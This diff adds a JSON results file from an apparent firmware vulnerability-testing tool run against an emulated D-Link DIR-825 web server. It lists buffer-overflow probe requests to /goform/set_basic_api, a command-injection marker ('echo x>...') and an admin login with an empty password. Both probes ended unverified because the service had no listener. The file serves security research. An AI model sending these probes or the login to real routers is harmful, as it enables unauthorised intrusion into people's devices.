@@ -1,0 +1,158 @@
+{
+  "counts": {
+    "crash": 0,
+    "no-crash": 0,
+    "no-listener": 2,
+    "not-run": 0,
+    "env-broken": 0,
+    "exec-confirmed": 0,
+    "observation-confirmed": 0
+  },
+  "verdicts": {
+    "dynamic_confirmed": 0,
+    "dynamic_crash": 0,
+    "dynamic_unverified": 2,
+    "dynamic_no_crash": 0
+  },
+  "chains": 2,
+  "positive": 0,
+  "control": {
+    "status": "no-listener",
+    "detail": "服务没起来"
+  },
+  "env_broken": false,
+  "note": "no-listener 与 no-crash 分开统计；no-crash 不等于没有漏洞",
+  "schema": "mango-dynamic/1",
+  "results": [
+    {
+      "chain_index": 7,
+      "function": "set_basic_api",
+      "address": "0x41b6b0",
+      "endpoint": "",
+      "recipe_id": null,
+      "request_source": "generic",
+      "source": "get_cgi",
+      "source_param": "input",
+      "sink": "strcpy",
+      "sink_category": "bof",
+      "via": "a2",
+      "verdict": "dynamic_unverified",
+      "rows": [
+        {
+          "req": {
+            "function": "set_basic_api",
+            "sink": "strcpy",
+            "sink_category": "bof",
+            "param": "input",
+            "value": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "path": "/goform/set_basic_api",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "70",
+              "Connection": "close"
+            },
+            "body": "input=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "channel": "form",
+            "desc": "input 塞 64 字节 数据"
+          },
+          "pre_requests": [],
+          "result": {
+            "status": "no-listener",
+            "detail": "pre-request sequence needs a shared service session"
+          }
+        }
+      ]
+    },
+    {
+      "chain_index": 8,
+      "function": "set_basic_api",
+      "address": "0x41b6b0",
+      "endpoint": "",
+      "recipe_id": null,
+      "request_source": "generic",
+      "source": "get_cgi",
+      "source_param": "input",
+      "sink": "sprintf",
+      "sink_category": "bof",
+      "via": "nvram_wepkey_value",
+      "verdict": "dynamic_unverified",
+      "rows": [
+        {
+          "req": {
+            "function": "set_basic_api",
+            "sink": "sprintf",
+            "sink_category": "bof",
+            "param": "input",
+            "value": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "path": "/goform/set_basic_api",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "70",
+              "Connection": "close"
+            },
+            "body": "input=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+            "channel": "form",
+            "desc": "input 塞 64 字节 数据"
+          },
+          "pre_requests": [],
+          "result": {
+            "status": "no-listener",
+            "detail": "pre-request sequence needs a shared service session"
+          }
+        }
+      ]
+    }
+  ],
+  "skipped": [],
+  "measurements": {
+    "arch": "mipsel",
+    "runtime": "chroot+qemu-mipsel",
+    "binary": "/home/vboxuser/dir825-rootfs-clean-20261228l/sbin/httpd",
+    "binary_sha256": "6e6b2590d291be3c0cadea95e2dd82ee0b28c7e0c9802511bda970f5d97c508f",
+    "port": 80,
+    "dry_run": false,
+    "max_payloads": 6,
+    "timeout": 4.0,
+    "cmd": "echo x>m86992f42d4",
+    "check": "m86992f42d4",
+    "check_search": true,
+    "short_check": "q8",
+    "one_shot": false,
+    "retry_on_error": true,
+    "rootfs": "/home/vboxuser/dir825-rootfs-clean-20261228l",
+    "host": "192.168.0.1",
+    "bootstrap_path": null,
+    "use_recipes": false,
+    "external_service": true,
+    "multicast_interface": null,
+    "child_signal_monitor": true,
+    "pre_requests": {
+      "schema": "mango-dynamic-pre-request/1",
+      "name": "accepted-adapter-auth",
+      "description": "login/auth HTTP sequence from the accepted adapter",
+      "steps": [
+        {
+          "method": "POST",
+          "path": "/login.cgi",
+          "fields": null,
+          "body": "html_response_page=login.asp&login_name=YWRtaW4=&login_pass=&graph_id=&alert_id=0&login_n=admin&log_pass=&graph_code=&login=1",
+          "headers": {
+            "Content-Type": "application/x-www-form-urlencoded"
+          },
+          "dhmapi_without_login": "",
+          "note": "accepted-adapter auth: reach_authenticated_request"
+        }
+      ]
+    }
+  },
+  "generated_at": 1798456864.37546,
+  "binary": "/home/vboxuser/dir825-rootfs-clean-20261228l/sbin/httpd"
+}
